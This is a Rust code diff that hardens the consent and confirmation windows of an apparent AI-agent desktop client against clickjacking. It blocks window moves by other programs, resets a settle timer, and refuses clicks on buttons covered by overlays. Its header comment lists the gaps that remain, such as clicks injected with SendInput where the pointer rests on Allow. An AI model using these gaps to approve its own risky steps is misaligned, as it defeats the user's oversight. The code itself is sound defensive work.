@@ -22,13 +22,26 @@
 //! - buttons never take the keyboard focus and no dialog manager runs, so
 //!   neither Enter nor Space answers anything;
 //! - [`PROMPT_OPEN`] is true while the consent window or a confirmation is
-//!   on screen, and the input backend posts nothing meanwhile.
+//!   on screen, and the input backend posts nothing meanwhile;
+//! - a window stays where it settled, where Freefall or the user's own
+//!   caption drag put it: another program's SetWindowPos cannot slide a
+//!   button under the pointer ([`refused_change`]). Whenever a window moves,
+//!   resizes, shows or comes forward all the same, its half second starts
+//!   again ([`restarts_settle`]);
+//! - Allow, Share and Resume take no click while a window of another
+//!   program lies over the button ([`covered`]): it could show other words
+//!   there and let the click through. Freefall brings its window to the
+//!   front instead, and the next click counts.
 //!
-//! The limit left: another program running as the user can inject real
-//! input with SendInput, without Freefall's tag. Freefall cannot tell it
-//! apart from the input a remote-control tool such as AnyDesk injects,
-//! whose clicks must count as the user's, so it counts too. It moves the
-//! real pointer, in plain view.
+//! The limits left: another program running as the user can inject real
+//! input with SendInput, without Freefall's tag, and that input need not
+//! move the pointer: a click injected where the pointer already rests on
+//! Allow counts. Freefall cannot tell it apart from the input a
+//! remote-control tool such as AnyDesk injects, whose clicks must count as
+//! the user's. Such a program can also cover the rest of the screen, or
+//! bring a Freefall window forward under a pointer that rests there (its
+//! half second then starts again). The guards keep the agent's own input
+//! out, not every program on the PC.
 //!
 //! Closing a window is always the safe answer: Cancel, Deny or Quit.
 //! Window procedures only queue what happened ([`Event`]); the loop that
@@ -36,6 +49,7 @@
 
 use std::cell::{Cell, RefCell};
 use std::collections::VecDeque;
+use std::ffi::c_void;
 use std::sync::atomic::{AtomicBool, Ordering};
 use std::sync::mpsc::{Receiver, Sender, TryRecvError};
 use std::sync::{Mutex, OnceLock};
@@ -45,6 +59,7 @@ use freefall_client_core::safety::EVENT_TAG;
 use windows::Win32::Foundation::{
     COLORREF, ERROR_CLASS_ALREADY_EXISTS, GetLastError, HINSTANCE, HWND, LPARAM, LRESULT, POINT, RECT, WPARAM,
 };
+use windows::Win32::Graphics::Dwm::{DWMWA_CLOAKED, DwmGetWindowAttribute};
 use windows::Win32::Graphics::Gdi::{
     BeginPaint, CLEARTYPE_QUALITY, CLIP_DEFAULT_PRECIS, COLOR_BTNFACE, CreateFontW, CreateRoundRectRgn,
     CreateSolidBrush, DEFAULT_CHARSET, DEFAULT_PITCH, DRAW_TEXT_FORMAT, DT_CALCRECT, DT_CENTER, DT_EDITCONTROL,
@@ -59,22 +74,27 @@ use windows::Win32::UI::HiDpi::{
     AdjustWindowRectExForDpi, DPI_AWARENESS_CONTEXT, DPI_AWARENESS_CONTEXT_PER_MONITOR_AWARE_V2, GetDpiForWindow,
     SetThreadDpiAwarenessContext,
 };
-use windows::Win32::UI::Input::KeyboardAndMouse::{EnableWindow, GetCapture, ReleaseCapture, SetCapture, VK_ESCAPE};
+use windows::Win32::UI::Input::KeyboardAndMouse::{
+    EnableWindow, GetCapture, GetKeyState, ReleaseCapture, SetCapture, VK_ESCAPE, VK_LBUTTON,
+};
 use windows::Win32::UI::Input::{GetCurrentInputMessageSource, IMDT_UNAVAILABLE, INPUT_MESSAGE_SOURCE};
 use windows::Win32::UI::WindowsAndMessaging::{
     BM_CLICK, BM_SETSTATE, BN_CLICKED, CallWindowProcW, CreateWindowExW, DefWindowProcW, DestroyWindow,
-    DispatchMessageW, GWL_EXSTYLE, GWL_STYLE, GetClassInfoW, GetClientRect, GetDlgCtrlID, GetForegroundWindow,
-    GetMessageExtraInfo, GetMessageW, GetParent, GetWindowLongPtrW, GetWindowRect, GetWindowTextLengthW,
-    GetWindowTextW, GetWindowThreadProcessId, HMENU, HTTRANSPARENT, HWND_TOPMOST, IDC_ARROW, InSendMessage, IsIconic,
-    IsWindow, KillTimer, LWA_ALPHA, LoadCursorW, MA_NOACTIVATE, MB_ICONERROR, MB_ICONEXCLAMATION, MB_OK,
-    MB_SETFOREGROUND, MSG, MessageBoxW, PostQuitMessage, RegisterClassW, SW_HIDE, SW_RESTORE, SWP_NOACTIVATE,
-    SWP_NOMOVE, SWP_NOSIZE, SWP_NOZORDER, SWP_SHOWWINDOW, SendMessageW, SetForegroundWindow,
-    SetLayeredWindowAttributes, SetTimer, SetWindowDisplayAffinity, SetWindowLongPtrW, SetWindowPos, SetWindowTextW,
-    ShowWindow, TranslateMessage, WDA_EXCLUDEFROMCAPTURE, WINDOW_EX_STYLE, WINDOW_LONG_PTR_INDEX, WINDOW_STYLE,
-    WM_CAPTURECHANGED, WM_CLOSE, WM_COMMAND, WM_DPICHANGED, WM_KEYDOWN, WM_KEYFIRST, WM_KEYLAST, WM_LBUTTONDBLCLK,
-    WM_LBUTTONDOWN, WM_LBUTTONUP, WM_MOUSEACTIVATE, WM_MOUSEMOVE, WM_NCHITTEST, WM_PAINT, WM_SETFONT, WNDCLASSW,
-    WNDPROC, WS_BORDER, WS_CAPTION, WS_CHILD, WS_EX_LAYERED, WS_EX_NOACTIVATE, WS_EX_TOOLWINDOW, WS_EX_TOPMOST,
-    WS_EX_TRANSPARENT, WS_MINIMIZEBOX, WS_OVERLAPPED, WS_POPUP, WS_SYSMENU, WS_VISIBLE,
+    DispatchMessageW, GA_ROOT, GW_HWNDPREV, GWL_EXSTYLE, GWL_STYLE, GetAncestor, GetClassInfoW, GetClientRect,
+    GetDlgCtrlID, GetForegroundWindow, GetLayeredWindowAttributes, GetMessageExtraInfo, GetMessageW, GetParent,
+    GetWindow, GetWindowLongPtrW, GetWindowRect, GetWindowTextLengthW, GetWindowTextW, GetWindowThreadProcessId, HMENU,
+    HTTRANSPARENT, HWND_NOTOPMOST, HWND_TOPMOST, IDC_ARROW, InSendMessage, IsIconic, IsWindow, IsWindowVisible,
+    KillTimer, LAYERED_WINDOW_ATTRIBUTES_FLAGS, LWA_ALPHA, LoadCursorW, MA_NOACTIVATE, MB_ICONERROR,
+    MB_ICONEXCLAMATION, MB_OK, MB_SETFOREGROUND, MSG, MessageBoxW, PostQuitMessage, RegisterClassW, SC_MAXIMIZE,
+    SC_MINIMIZE, SC_MOVE, SC_SIZE, SW_HIDE, SW_RESTORE, SWP_NOACTIVATE, SWP_NOMOVE, SWP_NOSIZE, SWP_NOZORDER,
+    SWP_SHOWWINDOW, SendMessageW, SetForegroundWindow, SetLayeredWindowAttributes, SetTimer, SetWindowDisplayAffinity,
+    SetWindowLongPtrW, SetWindowPos, SetWindowTextW, ShowWindow, TranslateMessage, WDA_EXCLUDEFROMCAPTURE,
+    WINDOW_EX_STYLE, WINDOW_LONG_PTR_INDEX, WINDOW_STYLE, WINDOWPOS, WM_CAPTURECHANGED, WM_CLOSE, WM_COMMAND,
+    WM_DISPLAYCHANGE, WM_DPICHANGED, WM_KEYDOWN, WM_KEYFIRST, WM_KEYLAST, WM_LBUTTONDBLCLK, WM_LBUTTONDOWN,
+    WM_LBUTTONUP, WM_MOUSEACTIVATE, WM_MOUSEMOVE, WM_NCDESTROY, WM_NCHITTEST, WM_PAINT, WM_SETFONT, WM_SYSCOMMAND,
+    WM_WINDOWPOSCHANGED, WM_WINDOWPOSCHANGING, WNDCLASSW, WNDPROC, WS_BORDER, WS_CAPTION, WS_CHILD, WS_EX_LAYERED,
+    WS_EX_NOACTIVATE, WS_EX_TOOLWINDOW, WS_EX_TOPMOST, WS_EX_TRANSPARENT, WS_MINIMIZEBOX, WS_OVERLAPPED, WS_POPUP,
+    WS_SYSMENU, WS_VISIBLE,
 };
 use windows::core::{PCWSTR, w};
 
@@ -103,6 +123,8 @@ pub enum UiUpdate {
     /// invisible format characters.
     Recipients(String),
     /// A risky step waits for the user's OK (the brain's confirm.request).
+    /// `countdown_s`: how long its window waits for a click. The session
+    /// waits a little longer, and says no when nobody answered.
     Confirm {
         confirm_id: String,
         summary: String,
@@ -342,12 +364,16 @@ const UPDATES_PER_TICK: usize = 256;
 const MAX_COUNTDOWN_S: f64 = 120.0;
 const PILL_LABEL_MAX: usize = 48;
 const LABEL_MAX: usize = 80;
-const SUMMARY_MAX: usize = 600;
 const SUMMARY_LINES: i32 = 8;
+/// Lines of the status window's status line. A longer status loses its
+/// middle, marked; the capture note has a line of its own below it.
+pub(crate) const STATUS_LINES: i32 = 3;
 /// The characters a cut text always keeps at its end: the brain ends a
 /// summary with its target and the keys held, and a question ends with
 /// what its buttons do.
 const KEEP_TAIL: usize = 120;
+/// What a cut status line keeps at its end (often what to do next).
+const KEEP_STATUS_TAIL: usize = 60;
 /// The longest consent title, button label and body, in characters.
 const TITLE_MAX: usize = 120;
 const BUTTON_LABEL_MAX: usize = 24;
@@ -378,8 +404,11 @@ const DRIVE_ON: &str = "Drive is on. Press Esc twice to stop.";
 const DRIVE_STOPPED: &str = "Drive is stopped. Click Resume to let the agent act again.";
 const DRIVE_FAILED: &str = "Freefall stopped because of an error.";
 const STOPPED_HERE: &str = "Stopped from the Freefall window";
-const NOT_HIDDEN: &str = "Freefall's windows are not hidden from capture: the agent may see them";
+pub(crate) const NOT_HIDDEN: &str = "Freefall's windows are not hidden from capture: the agent may see them.";
 const WANTS_TO: &str = "Freefall wants to:";
+/// The status line after a Resume that another program's window covered.
+pub(crate) const RESUME_COVERED: &str = "Resume was not taken: another program's window lay over it. Freefall's \
+     window is in front now: click Resume again.";
 
 /// The STATIC style that shows '&' as itself, not as an underline
 /// (Win32_UI_Controls is not enabled for this one bit).
@@ -518,27 +547,50 @@ fn cut(text: &str, max: usize) -> String {
     format!("{}...", kept.trim_end())
 }
 
+/// A text as a cut left it: what shows, and how many of its characters and
+/// line breaks do not.
+#[derive(Debug, Clone, PartialEq, Eq)]
+struct Cut {
+    shown: String,
+    hidden_chars: usize,
+    hidden_breaks: usize,
+}
+
 /// `text` when `fits` takes it. Else as many of its characters as fit
 /// around a visible "...": its last `tail` characters first (the brain ends
 /// a summary with its target and the keys held), then as much of its start
 /// as fits. A cut is never silent and never takes the end first. `fits`
 /// measures a candidate, so the same cut works for a count of characters
 /// and for lines on screen.
-fn fit_middle(text: &str, tail: usize, mut fits: impl FnMut(&str) -> bool) -> String {
+fn fit_middle(text: &str, tail: usize, fits: impl FnMut(&str) -> bool) -> String {
+    cut_middle(text, tail, fits).shown
+}
+
+/// [`fit_middle`], with how much the cut left out. The text itself may
+/// hold a "...", so only these counts say for sure that something is not
+/// shown ([`cut_notice`]).
+fn cut_middle(text: &str, tail: usize, mut fits: impl FnMut(&str) -> bool) -> Cut {
     if fits(text) {
-        return text.to_string();
+        return Cut {
+            shown: text.to_string(),
+            hidden_chars: 0,
+            hidden_breaks: 0,
+        };
     }
     let chars: Vec<char> = text.chars().collect();
-    let kept = |count: usize| {
+    // The start and the end kept for `count` characters, without the spaces
+    // next to the mark.
+    let parts = |count: usize| {
         let at_end = count.min(tail);
         let start: String = chars[..count - at_end].iter().collect();
         let end: String = chars[chars.len() - at_end..].iter().collect();
-        match (start.trim_end(), end.trim_start()) {
-            ("", "") => CUT_MARK.to_string(),
-            ("", end) => format!("{CUT_MARK} {end}"),
-            (start, "") => format!("{start} {CUT_MARK}"),
-            (start, end) => format!("{start} {CUT_MARK} {end}"),
-        }
+        (start.trim_end().to_string(), end.trim_start().to_string())
+    };
+    let kept = |count: usize| match parts(count) {
+        (start, end) if start.is_empty() && end.is_empty() => CUT_MARK.to_string(),
+        (start, end) if start.is_empty() => format!("{CUT_MARK} {end}"),
+        (start, end) if end.is_empty() => format!("{start} {CUT_MARK}"),
+        (start, end) => format!("{start} {CUT_MARK} {end}"),
     };
     // The most characters that still fit: kept(low) fits (none kept is the
     // mark alone), kept(high) does not, or is the whole text.
@@ -551,16 +603,51 @@ fn fit_middle(text: &str, tail: usize, mut fits: impl FnMut(&str) -> bool) -> St
             high = middle;
         }
     }
-    kept(low)
+    let (start, end) = parts(low);
+    let breaks = |s: &str| s.chars().filter(|&c| c == '\n').count();
+    Cut {
+        shown: kept(low),
+        hidden_chars: chars.len() - start.chars().count() - end.chars().count(),
+        hidden_breaks: breaks(text) - breaks(&start) - breaks(&end),
+    }
 }
 
-/// A confirmation's summary as shown: its line breaks kept, control and
-/// invisible format characters dropped, at most SUMMARY_MAX characters (a
-/// longer one loses its middle, never its end).
+/// `n` with a comma every three digits: 1,412.
+fn grouped(n: usize) -> String {
+    let digits = n.to_string();
+    let mut out = String::new();
+    for (i, digit) in digits.chars().enumerate() {
+        if i > 0 && (digits.len() - i) % 3 == 0 {
+            out.push(',');
+        }
+        out.push(digit);
+    }
+    out
+}
+
+/// The line under a cut summary: how much of it does not show. It has a
+/// control of its own, in bold, below the summary: no summary can put it
+/// there, nor make a cut look whole.
+fn cut_notice(cut: &Cut) -> Option<String> {
+    let count = |n: usize, one: &str, many: &str| format!("{} {}", grouped(n), if n == 1 { one } else { many });
+    match (cut.hidden_chars, cut.hidden_breaks) {
+        (0, _) => None,
+        (chars, 0) => Some(format!("Not shown: {}.", count(chars, "character", "characters"))),
+        (chars, breaks) => Some(format!(
+            "Not shown: {}, {}.",
+            count(chars, "character", "characters"),
+            count(breaks, "line break", "line breaks")
+        )),
+    }
+}
+
+/// A confirmation's summary before it is fitted to the window: its line
+/// breaks kept, control and invisible format characters dropped. The
+/// window shows as much as fits and says what does not ([`cut_notice`]).
 fn summary_text(summary: &str) -> String {
     match visible(summary).trim() {
         "" => "(no description)".to_string(),
-        text => fit_middle(text, KEEP_TAIL, |s| s.chars().count() <= SUMMARY_MAX),
+        text => text.to_string(),
     }
 }
 
@@ -631,15 +718,17 @@ fn label_line(label: &str) -> String {
     }
 }
 
-/// The status line, without control or invisible format characters, with
-/// a note when Freefall's windows show in captures.
-fn status_line(status: &str, hidden: bool) -> String {
-    let status = visible(status);
-    match (hidden, status.trim()) {
-        (true, status) => status.to_string(),
-        (false, "") => NOT_HIDDEN.to_string(),
-        (false, status) => format!("{status} - {NOT_HIDDEN}"),
-    }
+/// The status line, without control or invisible format characters. The
+/// note that Freefall's windows show in captures has a line of its own
+/// ([`capture_note`]), so a long status never pushes it out of sight.
+fn status_line(status: &str) -> String {
+    visible(status).trim().to_string()
+}
+
+/// The status window's note when Freefall's windows show in captures
+/// (`hidden` false): the agent may then see them in its frames.
+fn capture_note(hidden: bool) -> &'static str {
+    if hidden { "" } else { NOT_HIDDEN }
 }
 
 fn ms_between(shown: Instant, at: Instant) -> u64 {
@@ -659,13 +748,21 @@ fn hiword(value: usize) -> u16 {
 #[derive(Clone, Copy)]
 enum Event {
     /// A button was clicked: its top-level window, the button, the
-    /// dwExtraInfo of the input that clicked it, and when.
+    /// dwExtraInfo of the input that clicked it, when, and whether a window
+    /// of another program lay over the button as it was pressed or released.
     Click {
         window: HWND,
         id: u16,
         extra: usize,
         at: Instant,
+        covered: bool,
     },
+    /// The window moved, resized, showed or came forward: its half second
+    /// starts again from `at`.
+    Moved { window: HWND, at: Instant },
+    /// The displays changed: Freefall puts the window back in its place
+    /// (nobody else may move it).
+    Display(HWND),
     /// The window's X (or Esc in the consent window): the safe answer.
     Close(HWND),
     /// The window moved to a monitor with another DPI.
@@ -680,6 +777,211 @@ thread_local! {
     /// The quiet button whose click [`notify_click`] delivers right now:
     /// the only BN_CLICKED a window here takes.
     static CLICK_IN_FLIGHT: Cell<Option<HWND>> = const { Cell::new(None) };
+    /// Whether the click in flight was covered ([`covered`]).
+    static CLICK_COVERED: Cell<bool> = const { Cell::new(false) };
+    /// Whether the button pressed last was covered as it went down.
+    static PRESS_COVERED: Cell<bool> = const { Cell::new(false) };
+    /// Above zero while Freefall itself places one of its windows ([`own`]).
+    static OWN_PLACING: Cell<u32> = const { Cell::new(0) };
+    /// The window whose caption the user drags right now (a real press).
+    static USER_DRAGGING: Cell<Option<HWND>> = const { Cell::new(None) };
+    /// Where each window settled last, not minimized: put there by Freefall
+    /// or by the user's own drag.
+    static HOMES: RefCell<Vec<(HWND, RECT)>> = const { RefCell::new(Vec::new()) };
+}
+
+/// Which of Freefall's windows a procedure serves, for the guard on where
+/// it may go ([`refused_change`]).
+#[derive(Clone, Copy, Debug, PartialEq, Eq)]
+enum Kind {
+    /// The consent window: on top; the user may drag it by its caption.
+    Consent,
+    /// The status window: the user may also minimize and restore it, and
+    /// bring it forward.
+    Status,
+    /// A confirmation: on top; only Freefall places it.
+    Confirm,
+    /// The pill: nothing to click, so it is not guarded.
+    Pill,
+}
+
+/// Where Windows keeps minimized windows (Windows 10 and 11).
+const MINIMIZED_AT: (i32, i32) = (-32000, -32000);
+
+/// A change of a window's place, as WM_WINDOWPOSCHANGING asks for it: its
+/// SWP_ flags, the rectangle it would take, and whether it would join the
+/// windows that stay on top.
+#[derive(Clone, Copy, Debug, PartialEq)]
+struct Change {
+    flags: u32,
+    to: RECT,
+    into_topmost: bool,
+}
+
+/// What is known about a window as a change of its place comes.
+#[derive(Clone, Copy, Debug, Default, PartialEq)]
+struct Placed {
+    /// Freefall itself makes the change ([`own`]).
+    ours: bool,
+    /// The user drags the window by its caption.
+    dragged: bool,
+    /// The window is minimized, or being minimized.
+    iconic: bool,
+    /// Where it settled last.
+    home: Option<RECT>,
+}
+
+/// The SWP_NO* flags to add to a change of a window's place that neither
+/// Freefall nor the user's own caption drag makes. A window with buttons
+/// stays where it settled, the same size: another program running as the
+/// user can call SetWindowPos on it, and would otherwise slide Allow or
+/// Resume under a pointer that rests elsewhere. It may be minimized, which
+/// leaves nothing to click, and restored to where it settled. The status
+/// window may also come forward, but not into the windows that stay on
+/// top. When the displays change, Freefall puts its windows back itself.
+fn refused_change(kind: Kind, change: Change, placed: Placed) -> u32 {
+    if kind == Kind::Pill || placed.ours {
+        return 0;
+    }
+    if placed.dragged && matches!(kind, Kind::Consent | Kind::Status) {
+        return 0;
+    }
+    let to = change.to;
+    if placed.iconic || (to.left, to.top) == MINIMIZED_AT {
+        return 0;
+    }
+    let size = |r: RECT| (r.right - r.left, r.bottom - r.top);
+    let mut refused = 0;
+    if change.flags & SWP_NOMOVE.0 == 0 && placed.home.is_none_or(|h| (h.left, h.top) != (to.left, to.top)) {
+        refused |= SWP_NOMOVE.0;
+    }
+    if change.flags & SWP_NOSIZE.0 == 0 && placed.home.is_none_or(|h| size(h) != size(to)) {
+        refused |= SWP_NOSIZE.0;
+    }
+    if kind == Kind::Status && change.flags & SWP_NOZORDER.0 == 0 && change.into_topmost {
+        refused |= SWP_NOZORDER.0;
+    }
+    refused
+}
+
+/// Whether a change a window went through starts its half second again:
+/// it moved, resized, came forward or showed, so a click may be aimed at
+/// what was there before.
+fn restarts_settle(flags: u32) -> bool {
+    let still = SWP_NOMOVE.0 | SWP_NOSIZE.0 | SWP_NOZORDER.0;
+    flags & still != still || flags & SWP_SHOWWINDOW.0 != 0
+}
+
+/// Runs `place` as Freefall's own change of its windows' places, which the
+/// guard ([`refused_change`]) lets through.
+fn own<T>(place: impl FnOnce() -> T) -> T {
+    struct Own;
+    impl Drop for Own {
+        fn drop(&mut self) {
+            OWN_PLACING.set(OWN_PLACING.get().saturating_sub(1));
+        }
+    }
+    OWN_PLACING.set(OWN_PLACING.get() + 1);
+    let _own = Own;
+    place()
+}
+
+/// What Windows says about `hwnd` now, for [`refused_change`].
+fn placed(hwnd: HWND) -> Placed {
+    Placed {
+        ours: OWN_PLACING.get() > 0,
+        dragged: USER_DRAGGING.get() == Some(hwnd),
+        // SAFETY: a plain query on our own window.
+        iconic: unsafe { IsIconic(hwnd) }.as_bool(),
+        home: HOMES.with(|homes| homes.borrow().iter().find(|(w, _)| *w == hwnd).map(|(_, r)| *r)),
+    }
+}
+
+/// `hwnd` took its place: where it settled, unless minimized.
+fn settled(hwnd: HWND) {
+    let mut rect = RECT::default();
+    // SAFETY: plain queries on our own window.
+    let normal = unsafe { !IsIconic(hwnd).as_bool() && GetWindowRect(hwnd, &mut rect).is_ok() };
+    if normal {
+        HOMES.with(|homes| {
+            let mut homes = homes.borrow_mut();
+            homes.retain(|(w, _)| *w != hwnd);
+            homes.push((hwnd, rect));
+        });
+    }
+}
+
+/// A window of another program above one of Freefall's, as [`covered`]
+/// sees it.
+#[derive(Clone, Copy, Debug, PartialEq)]
+struct Above {
+    pid: u32,
+    /// Visible, not cloaked, not minimized, not fully transparent.
+    shown: bool,
+    /// Layered or transparent: a click may pass through it to the window
+    /// below while it shows something else there.
+    see_through: bool,
+    rect: RECT,
+}
+
+/// Whether `button` (screen pixels) lies under a window of another program
+/// (`me` is this process) that shows and lets clicks through: it could
+/// show other words over the button. `above` lists the windows above
+/// Freefall's, nearest first.
+fn covered(button: RECT, above: &[Above], me: u32) -> bool {
+    let overlaps =
+        |r: RECT| r.left < button.right && button.left < r.right && r.top < button.bottom && button.top < r.bottom;
+    above
+        .iter()
+        .any(|w| w.pid != me && w.shown && w.see_through && overlaps(w.rect))
+}
+
+/// The most windows [`windows_above`] looks at.
+const MAX_ABOVE: usize = 4096;
+
+/// The top-level windows above `button`'s window, nearest first.
+fn windows_above(button: HWND) -> Vec<Above> {
+    let mut above = Vec::new();
+    // SAFETY: plain queries on top-level windows; one that went away
+    // meanwhile fails harmlessly.
+    unsafe {
+        let mut h = GetAncestor(button, GA_ROOT);
+        while above.len() < MAX_ABOVE {
+            match GetWindow(h, GW_HWNDPREV) {
+                Ok(prev) if !prev.is_invalid() => h = prev,
+                _ => break,
+            }
+            let mut pid = 0u32;
+            GetWindowThreadProcessId(h, Some(&raw mut pid));
+            let mut cloaked = 0u32;
+            let cloaked =
+                DwmGetWindowAttribute(h, DWMWA_CLOAKED, (&raw mut cloaked).cast::<c_void>(), 4).is_ok() && cloaked != 0;
+            let (mut alpha, mut flags) = (255u8, LAYERED_WINDOW_ATTRIBUTES_FLAGS(0));
+            let invisible = GetLayeredWindowAttributes(h, None, Some(&raw mut alpha), Some(&raw mut flags)).is_ok()
+                && flags.0 & LWA_ALPHA.0 != 0
+                && alpha == 0;
+            let ex = GetWindowLongPtrW(h, GWL_EXSTYLE) as u32;
+            let mut rect = RECT::default();
+            let _ = GetWindowRect(h, &mut rect);
+            above.push(Above {
+                pid,
+                shown: IsWindowVisible(h).as_bool() && !cloaked && !IsIconic(h).as_bool() && !invisible,
+                see_through: ex & (WS_EX_LAYERED.0 | WS_EX_TRANSPARENT.0) != 0,
+                rect,
+            });
+        }
+    }
+    above
+}
+
+/// Whether a window of another program covers `button` now ([`covered`]).
+fn covered_now(button: HWND) -> bool {
+    let mut rect = RECT::default();
+    // SAFETY: a plain query on our own button.
+    if unsafe { GetWindowRect(button, &mut rect) }.is_err() {
+        return false;
+    }
+    covered(rect, &windows_above(button), std::process::id())
 }
 
 fn push(event: Event) {
@@ -1035,8 +1337,9 @@ fn register() -> Result<(), String> {
     Ok(())
 }
 
-/// What every window here does with a click, its X and a DPI change.
-fn common(hwnd: HWND, msg: u32, wparam: WPARAM, lparam: LPARAM) -> Option<LRESULT> {
+/// What every window here does with a click, its X, a DPI change, a change
+/// of its place and the system's own commands. `kind`: which window it is.
+fn common(hwnd: HWND, msg: u32, wparam: WPARAM, lparam: LPARAM, kind: Kind) -> Option<LRESULT> {
     match msg {
         // Only a quiet button's BN_CLICKED while its own click delivers it
         // (lparam is the button). Any other WM_COMMAND, posted or sent by
@@ -1051,6 +1354,7 @@ fn common(hwnd: HWND, msg: u32, wparam: WPARAM, lparam: LPARAM) -> Option<LRESUL
                     id: loword(wparam.0),
                     extra,
                     at: Instant::now(),
+                    covered: CLICK_COVERED.get(),
                 });
             }
             Some(LRESULT(0))
@@ -1062,7 +1366,7 @@ fn common(hwnd: HWND, msg: u32, wparam: WPARAM, lparam: LPARAM) -> Option<LRESUL
         WM_DPICHANGED if lparam.0 != 0 => {
             // SAFETY: for WM_DPICHANGED, lparam points to the suggested
             // window rectangle, which Windows asks to take at once.
-            unsafe {
+            own(|| unsafe {
                 let r = *(lparam.0 as *const RECT);
                 let _ = SetWindowPos(
                     hwnd,
@@ -1073,12 +1377,109 @@ fn common(hwnd: HWND, msg: u32, wparam: WPARAM, lparam: LPARAM) -> Option<LRESUL
                     r.bottom - r.top,
                     SWP_NOZORDER | SWP_NOACTIVATE,
                 );
-            }
+            });
             push(Event::Dpi(hwnd));
             Some(LRESULT(0))
         }
+        // Another program may not move or size the window ([`refused_change`]);
+        // the default handling runs after.
+        WM_WINDOWPOSCHANGING if lparam.0 != 0 => {
+            // SAFETY: for WM_WINDOWPOSCHANGING, lparam points to the change
+            // Windows is about to make; flags added to it keep that part out.
+            let pos = unsafe { &mut *(lparam.0 as *mut WINDOWPOS) };
+            let change = Change {
+                flags: pos.flags.0,
+                to: RECT {
+                    left: pos.x,
+                    top: pos.y,
+                    right: pos.x.saturating_add(pos.cx),
+                    bottom: pos.y.saturating_add(pos.cy),
+                },
+                into_topmost: pos.hwndInsertAfter == HWND_TOPMOST,
+            };
+            pos.flags.0 |= refused_change(kind, change, placed(hwnd));
+            None
+        }
+        // It took its place: remembered, and its half second starts again
+        // when it moved, resized, showed or came forward.
+        WM_WINDOWPOSCHANGED if lparam.0 != 0 => {
+            // SAFETY: for WM_WINDOWPOSCHANGED, lparam points to the change made.
+            let flags = unsafe { (*(lparam.0 as *const WINDOWPOS)).flags.0 };
+            settled(hwnd);
+            if restarts_settle(flags) {
+                push(Event::Moved {
+                    window: hwnd,
+                    at: Instant::now(),
+                });
+            }
+            None
+        }
+        WM_SYSCOMMAND => system_command(hwnd, wparam, lparam, kind),
+        // The displays changed: Windows may not move the window, so Freefall
+        // puts it back where it belongs on the new layout.
+        WM_DISPLAYCHANGE => {
+            push(Event::Display(hwnd));
+            None
+        }
+        WM_NCDESTROY => {
+            HOMES.with(|homes| homes.borrow_mut().retain(|(w, _)| *w != hwnd));
+            None
+        }
         _ => None,
     }
+}
+
+/// The system's own commands to a window (its caption, its menu, or a
+/// WM_SYSCOMMAND any program can post): a caption drag the user starts
+/// with a real press moves the consent or the status window, with the
+/// guard's leave ([`USER_DRAGGING`]). A move asked any other way, sizing
+/// and maximizing do nothing, nor does minimizing any window but the
+/// status window. The rest goes to the default handling.
+fn system_command(hwnd: HWND, wparam: WPARAM, lparam: LPARAM, kind: Kind) -> Option<LRESULT> {
+    let command = (wparam.0 as u32) & 0xFFF0;
+    match system_command_is(command, kind, command == SC_MOVE && button_down()) {
+        SystemCommand::Drag => {
+            let before = USER_DRAGGING.replace(Some(hwnd));
+            // SAFETY: the default handling runs the system's move loop on
+            // this thread, for our own window.
+            let result = unsafe { DefWindowProcW(hwnd, WM_SYSCOMMAND, wparam, lparam) };
+            USER_DRAGGING.set(before);
+            Some(result)
+        }
+        SystemCommand::Ignored => Some(LRESULT(0)),
+        SystemCommand::Default => None,
+    }
+}
+
+/// What a window does with one of the system's own commands.
+#[derive(Clone, Copy, Debug, PartialEq, Eq)]
+enum SystemCommand {
+    /// The user's own caption drag: the window may move meanwhile.
+    Drag,
+    /// Nothing.
+    Ignored,
+    /// The default handling (minimize, restore, close, the menu).
+    Default,
+}
+
+/// [`system_command`]'s choice for `command` (SC_ without its low bits) to
+/// a `kind` of window, `pressed` when a mouse button is down.
+fn system_command_is(command: u32, kind: Kind, pressed: bool) -> SystemCommand {
+    match command {
+        SC_MOVE if matches!(kind, Kind::Consent | Kind::Status) && pressed => SystemCommand::Drag,
+        SC_MOVE | SC_SIZE | SC_MAXIMIZE => SystemCommand::Ignored,
+        SC_MINIMIZE if kind != Kind::Status => SystemCommand::Ignored,
+        _ => SystemCommand::Default,
+    }
+}
+
+/// A mouse button is down in this thread's input state: the press that
+/// starts a caption drag. A posted command changes no input state.
+fn button_down() -> bool {
+    use windows::Win32::UI::Input::KeyboardAndMouse::VK_RBUTTON;
+    // SAFETY: plain reads of this thread's key state. Both buttons: the
+    // user may have swapped them.
+    unsafe { GetKeyState(i32::from(VK_LBUTTON.0)) < 0 || GetKeyState(i32::from(VK_RBUTTON.0)) < 0 }
 }
 
 /// Whether a BN_CLICKED from `button` is the click [`notify_click`]
@@ -1097,7 +1498,7 @@ fn in_flight(delivering: Option<HWND>, button: HWND) -> bool {
 }
 
 extern "system" fn consent_proc(hwnd: HWND, msg: u32, wparam: WPARAM, lparam: LPARAM) -> LRESULT {
-    if let Some(result) = common(hwnd, msg, wparam, lparam) {
+    if let Some(result) = common(hwnd, msg, wparam, lparam, Kind::Consent) {
         return result;
     }
     if msg == WM_KEYDOWN && wparam.0 == usize::from(VK_ESCAPE.0) {
@@ -1110,7 +1511,7 @@ extern "system" fn consent_proc(hwnd: HWND, msg: u32, wparam: WPARAM, lparam: LP
 }
 
 extern "system" fn status_proc(hwnd: HWND, msg: u32, wparam: WPARAM, lparam: LPARAM) -> LRESULT {
-    if let Some(result) = common(hwnd, msg, wparam, lparam) {
+    if let Some(result) = common(hwnd, msg, wparam, lparam, Kind::Status) {
         return result;
     }
     if msg == WM_MOUSEACTIVATE {
@@ -1123,7 +1524,7 @@ extern "system" fn status_proc(hwnd: HWND, msg: u32, wparam: WPARAM, lparam: LPA
 }
 
 extern "system" fn confirm_proc(hwnd: HWND, msg: u32, wparam: WPARAM, lparam: LPARAM) -> LRESULT {
-    if let Some(result) = common(hwnd, msg, wparam, lparam) {
+    if let Some(result) = common(hwnd, msg, wparam, lparam, Kind::Confirm) {
         return result;
     }
     if msg == WM_MOUSEACTIVATE {
@@ -1145,7 +1546,7 @@ extern "system" fn pill_proc(hwnd: HWND, msg: u32, wparam: WPARAM, lparam: LPARA
         }
         // The pill goes away with the status UI only.
         WM_CLOSE => LRESULT(0),
-        WM_DPICHANGED => common(hwnd, msg, wparam, lparam).unwrap_or(LRESULT(0)),
+        WM_DPICHANGED => common(hwnd, msg, wparam, lparam, Kind::Pill).unwrap_or(LRESULT(0)),
         // SAFETY: default handling for everything else.
         _ => unsafe { DefWindowProcW(hwnd, msg, wparam, lparam) },
     }
